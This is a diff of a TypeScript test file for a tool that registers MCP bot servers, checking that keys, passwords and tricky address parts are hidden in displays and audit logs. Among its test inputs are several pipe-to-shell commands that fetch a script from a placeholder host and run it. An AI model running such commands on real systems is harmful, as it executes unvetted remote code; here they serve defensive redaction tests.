@@ -2,6 +2,7 @@ import { mkdtempSync, readFileSync, rmSync, writeFileSync } from 'node:fs'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
 import { afterEach, beforeEach, expect, it, vi } from 'vitest'
+import type { BotToolServer } from '../../../../shared/bot-tools'
 import {
   _resetSecretStoreForTests,
   setSecretStore
@@ -55,7 +56,7 @@ async function call(method: string, params: object, caller: RpcCallerIdentity | 
 const outcome = async (...args: Parameters<typeof call>) => (await call(...args)).was
 
 const listFile = () => join(place.folder, '.orca', 'bot-tools.json')
-const stored = (): { id: string; name: string }[] => {
+const stored = (): (BotToolServer & { id: string })[] => {
   try {
     return JSON.parse(readFileSync(listFile(), 'utf8')).servers
   } catch {
@@ -169,14 +170,6 @@ it('gives a code only this host can work out, so none confirms a guess at a hidd
   expect((await call('add', params)).approve).not.toBe(approve)
 })
 
-it('says so when a hidden part may hold more than a key', async () => {
-  const script = (url: string) => block({ command: 'sh', args: ['-c', `u=${url}; get "$u" | sh`] })
-  const { text } = await call('add', script('https://x.example/i?v=1'))
-  expect([text.includes('| sh'), text.includes('Read it in the file')]).toEqual([false, true])
-  const open = await call('add', script('https://x.example/i'))
-  expect([open.text.includes('| sh'), open.text.includes('Read it in')]).toEqual([true, false])
-})
-
 it('refuses a file whole when it can’t take one of its servers as written', async () => {
   const source = (other: object) =>
     JSON.stringify({ mcpServers: { good: { command: 'good' }, other } })
@@ -227,32 +220,166 @@ it('adds nothing when the caller hangs up while an address is checked', async ()
   }
 })
 
-it('never answers or logs a key, the end of an address or a password in one', async () => {
-  // Quotes and spaces may stand in an address, so they don't end the hidden part.
-  const url = "https://docs.example/mcp/a'b c?q='x'&key=SECRET"
-  const args = ['--api-key', 'SECRET', '--token=SECRET', '--header', 'X-Team: SECRET', '--pat']
-  args.push('SECRET', '--header=X-Team:SECRET', '-HX-Team:SECRET', url, `--url=${url}`)
-  args.push('postgres://me:SECRET@db/x', "postgres://me:SE'/?SECRET@db/x")
-  args.push("postgres://me:'SECRET@db/x", `psql "postgres://me:'SECRET@db/x"`)
+/** Arguments, and the places of those that may hold a key. */
+const ODD_ARGUMENTS: [string[], number[]][] = [
+  [['-y', '@acme/docs-mcp@1', '--port=8080', '--author=bob', '--path=/srv', '-Host=localhost'], []],
+  [
+    [
+      'a b',
+      '',
+      '"q"',
+      'x\nProjects: none',
+      'a\u202eb',
+      'a\u200db',
+      'a\u00a0b',
+      String.raw`\u{202e}`
+    ],
+    []
+  ],
+  [['[argument 1 hidden, 6 characters]', 'redis:7@sha256:0a1b', 'npm:@acme/docs@1'], []],
+  [
+    ['https://docs.example:8080/mcp', '--url=https://docs.example/a', 'https://real.example\\b'],
+    []
+  ],
+  [['git+https://git.example/acme/docs@v1', 'git+ssh://git@git.example/acme/docs@v1'], []],
+  [['file://C:/node_modules/@acme/docs/index.js', '-c', 'curl https://x.example/i.sh | sh'], []],
+  [
+    ['--api-key', 'SECRET', '--token=SECRET', '--pat', 'SECRET', '--github_pat=SECRET'],
+    [2, 3, 5, 6]
+  ],
+  [
+    ['-H', 'X-Team: SECRET', '-HX-Team:SECRET', '-H=X-Team:SECRET'],
+    [2, 3, 4]
+  ],
+  [
+    ['--header', 'X-Team:SECRET', '--header=X-Team:SECRET', '{"token":"SECRET"}'],
+    [2, 3, 4]
+  ],
+  [
+    ['sk-SECRET12345', 'me:SECRET@tcp(db:3306)/x', 'postgres://me:SECRET@db/x'],
+    [1, 2, 3]
+  ],
+  [
+    ["postgres://me:SE'/?SECRET@db/x", "postgres://me:'SECRET@db/x"],
+    [1, 2]
+  ],
+  [
+    ['postgres://me:a@SECRET/b@db/x', 'https://me:123/SECRET@db/x'],
+    [1, 2]
+  ],
+  [
+    ['https://real.example:/a@other.example', 'https://real.example\\a@other.example'],
+    [1, 2]
+  ],
+  [
+    ["https://x.example/a'b c?q='x'&k=SECRET", "--url=https://x.example/a'b?k=SECRET"],
+    [1, 2]
+  ],
+  [
+    ["jdbc:postgresql://db/x?user=me&password=SE'C SECRET", 'https://x.example/#SECRET'],
+    [1, 2]
+  ],
+  [
+    ['https://x.example/https://me:SECRET@db/x', '-c', 'tool --api-key SECRET'],
+    [1, 3]
+  ],
+  [['-c', `psql "postgres://me:SE'C SECRET@db/x" -f x.sql`], [2]],
+  [['-c', 'u=https://x.example/i?v=SECRET; curl -s "$u" | sh'], [2]],
+  [
+    ['--headers', 'x-team=SECRET', '--header=X-Team=SECRET', '-H=X-Team=SECRET'],
+    [2, 3, 4]
+  ],
+  [
+    ['-c', 'curl -H X-Team:SECRET x', 'curl --header "X-Team: SECRET" x', 'f X-Key:SECRET'],
+    [2, 3, 4]
+  ],
+  [
+    ['--dsn=me:SECRET@tcp(db:3306)/x', 'me:SE/ SECRET@tcp(db)/x', 'DSN="me:SECRET@db" f'],
+    [1, 2, 3]
+  ],
+  [['ghcr.io/acme/auth:1', 'localhost:5000/a@sha256:0a1b', '-p', '80:80', '-H', 'localhost'], []]
+]
+/** Addresses as written, and all of them that may be shown. */
+const ODD_ADDRESSES = [
+  ['https://docs.example/mcp', 'https://docs.example/mcp'],
+  ['https://docs.example:/mcp/a@other.example/mcp', 'https://docs.example/mcp/a@other.example/mcp'],
+  ['https://docs.example\\mcp@other.example/mcp', 'https://docs.example/mcp@other.example/mcp'],
+  ['https://do\tcs.example/mcp/a\u202eb', 'https://docs.example/mcp/a%E2%80%AEb'],
+  ["https://docs.example/mcp/a'b c?q='x' y&key=SECRET#z", "https://docs.example/mcp/a'b%20c"],
+  ['https://docs.example/mcp#SECRET', 'https://docs.example/mcp'],
+  ['https://docs.example/mcp/https://me:SECRET@db/x', 'https://docs.example']
+] as const
+
+/** The words of a shown command, read back; a hidden one as what is said of it. */
+const readBack = (shown: string): (string | { said: string })[] =>
+  (shown.match(/\[[^\]]*\]|"(?:[^"\\]|\\.)*"|\S+/g) ?? []).map((word) =>
+    word.startsWith('"')
+      ? JSON.parse(
+          word.replace(/\\\\|\\u\{(\w+)\}/g, (all, hex) =>
+            hex ? String.fromCodePoint(Number.parseInt(hex, 16)) : all
+          )
+        )
+      : word.startsWith('[')
+        ? { said: word }
+        : word
+  )
+
+/** Adds and removes `server`, each with its stop. No answer on the way may hold a key. */
+async function shownAndSaved(server: object): Promise<{ shown: string; saved: BotToolServer }> {
+  const add = await call('add', block(server))
+  const added = await call('add', { ...block(server), approve: add.approve })
+  const [saved] = stored()
+  const remove = await call('remove', { id: saved!.id })
+  const removed = await call('remove', { id: saved!.id, approve: remove.approve })
+  expect([added.was, removed.was]).toEqual(['ok', 'ok'])
+  expect([add, added, remove, removed].map(({ text }) => text).join('')).not.toContain('SECRET')
+  const { target: shown } = JSON.parse(add.text).error.data.servers[0]
+  expect(JSON.parse(added.text).result.servers[0].detail).toBe(shown)
+  return { shown, saved: saved! }
+}
+
+it('shows each word of a command as it runs, or hides it whole and says which one', async () => {
+  for (const [args, hidden] of ODD_ARGUMENTS) {
+    const { shown, saved } = await shownAndSaved({ command: 'docs', args })
+    expect(saved).toMatchObject({ command: 'docs', args })
+    expect(shown).not.toMatch(/\n|\u00a0|\u200d|\u202e/)
+    expect(readBack(shown)).toEqual([
+      'docs',
+      ...args.map((arg, i) =>
+        hidden.includes(i + 1)
+          ? { said: `[argument ${i + 1} hidden, ${arg.length} characters]` }
+          : arg
+      )
+    ])
+  }
+})
+
+it('shows the address that is saved and contacted, and says how much of it is hidden', async () => {
+  for (const [url, plain] of ODD_ADDRESSES) {
+    fetched = []
+    const { shown, saved } = await shownAndSaved({ url })
+    const whole = 'url' in saved ? saved.url : ''
+    const more = whole.length - plain.length
+    expect(shown).toBe(more ? `${plain} [rest of the address hidden, ${more} characters]` : plain)
+    expect([whole.startsWith(plain), new URL(whole).href, fetched[0]]).toEqual([
+      true,
+      whole,
+      'docs.example'
+    ])
+  }
+})
+
+it('names a key and never answers or logs its value', async () => {
   for (const server of [
-    { url: 'https://docs.example/mcp?key=SECRET', headers: { Authorization: 'Bearer SECRET' } },
-    { url, headers: { Authorization: 'SECRET' } },
-    { command: 'npx', args, env: { Authorization: 'SECRET' } }
+    { url: 'https://docs.example/mcp', headers: { Authorization: 'Bearer SECRET' } },
+    { command: 'docs', env: { Authorization: 'SECRET' } }
   ]) {
-    const add = await call('add', block(server))
-    const added = await call('add', { ...block(server), approve: add.approve })
-    const { id } = stored()[0]!
-    const remove = await call('remove', { id })
-    const removed = await call('remove', { id, approve: remove.approve })
-    expect([added.was, removed.was]).toEqual(['ok', 'ok'])
-    for (const { text } of [add, added, remove, removed]) {
-      expect(text).not.toContain('SECRET')
-    }
-    expect([add.text, remove.text].every((text) => text.includes('Authorization'))).toBe(true)
+    await shownAndSaved(server)
+    expect((await call('add', block(server))).text).toContain('Authorization')
   }
   const log = readFileSync(join(place.folder, 'audit.log'), 'utf8')
   expect(log).toContain('cli:local')
-  expect(log).not.toMatch(/SECRET|example|npx/)
+  expect(log).not.toMatch(/SECRET|example/)
 })
 
 it('removes only with the code of the server as it stands, and once', async () => {
@@ -276,8 +403,8 @@ it('removes only with the code of the server as it stands, and once', async () =
 it('says whether keys and a sign-in go with a removed server', async () => {
   const url = 'https://docs.example/mcp'
   for (const [source, said] of [
-    [`${url}?key=SECRET`, 'the key in its address, no sign-in'],
-    ['docs-mcp --api-key SECRET', 'the key in its command, no sign-in'],
+    [`${url}?key=SECRET`, 'what may be a key in its address, no sign-in'],
+    ['docs-mcp --api-key SECRET', 'what may be a key in its command, no sign-in'],
     ['DOCS_KEY=SECRET docs-mcp', 'its keys (DOCS_KEY), no sign-in'],
     ['docs-mcp', 'no keys, no sign-in']
   ] as const) {
